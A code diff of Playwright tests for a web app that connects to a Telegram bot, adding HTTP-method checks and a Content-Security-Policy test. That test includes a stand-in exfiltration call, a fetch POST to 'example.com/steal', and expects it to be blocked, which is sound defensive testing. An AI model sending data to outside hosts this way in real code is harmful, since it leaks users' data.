@@ -490,10 +490,12 @@ test('M5: offline, the session waits in the outbox and goes when back online', a
 
 test('M5: the app finds the chat by itself once the user writes to the bot', async ({ page }) => {
   const calls: string[] = [];
+  const methods: string[] = [];
   let written = false;
   await page.route('https://api.telegram.org/**', async (route) => {
-    const url = route.request().url();
+    const url = new URL(route.request().url()).pathname;
     calls.push(url.slice(url.lastIndexOf('/') + 1));
+    methods.push(route.request().method());
     const result = url.endsWith('/getMe')
       ? { id: 1, is_bot: true, username: 'mio_archivio_bot' }
       : url.endsWith('/getUpdates')
@@ -526,8 +528,29 @@ test('M5: the app finds the chat by itself once the user writes to the bot', asy
   await page.getByRole('button', { name: 'Collega' }).click();
   await expect(page.getByText('Collegato a Ada.', { exact: false })).toBeVisible();
   expect(calls).toEqual(['getMe', 'getUpdates', 'getUpdates', 'sendMessage']);
+  // Reads are plain GETs: an empty multipart POST is refused by Telegram (400).
+  expect(methods.slice(0, 3)).toEqual(['GET', 'GET', 'GET']);
   const { state } = (await readStore(page)) as { state: { settings: { telegram?: { chatId: string; chatName?: string } } } };
   expect(state.settings.telegram).toMatchObject({ chatId: '42', chatName: 'Ada' });
+});
+
+test('the page may reach only itself and api.telegram.org (Content-Security-Policy)', async ({ page }) => {
+  const violations: string[] = [];
+  page.on('console', (m) => {
+    if (/Content Security Policy/i.test(m.text())) violations.push(m.text());
+  });
+  const res = await page.goto('/');
+  expect(res?.headers()['content-security-policy']).toContain("connect-src 'self' https://api.telegram.org");
+  await write(page, 'Una frase.');
+  expect(violations).toEqual([]);
+  const elsewhere = await page.evaluate(() =>
+    fetch('https://example.com/steal', { method: 'POST', body: 'x' }).then(
+      () => 'sent',
+      () => 'blocked',
+    ),
+  );
+  expect(elsewhere).toBe('blocked');
+  expect(violations.length).toBeGreaterThan(0);
 });
 
 test('M5: a refused test message says what to fix', async ({ page }) => {
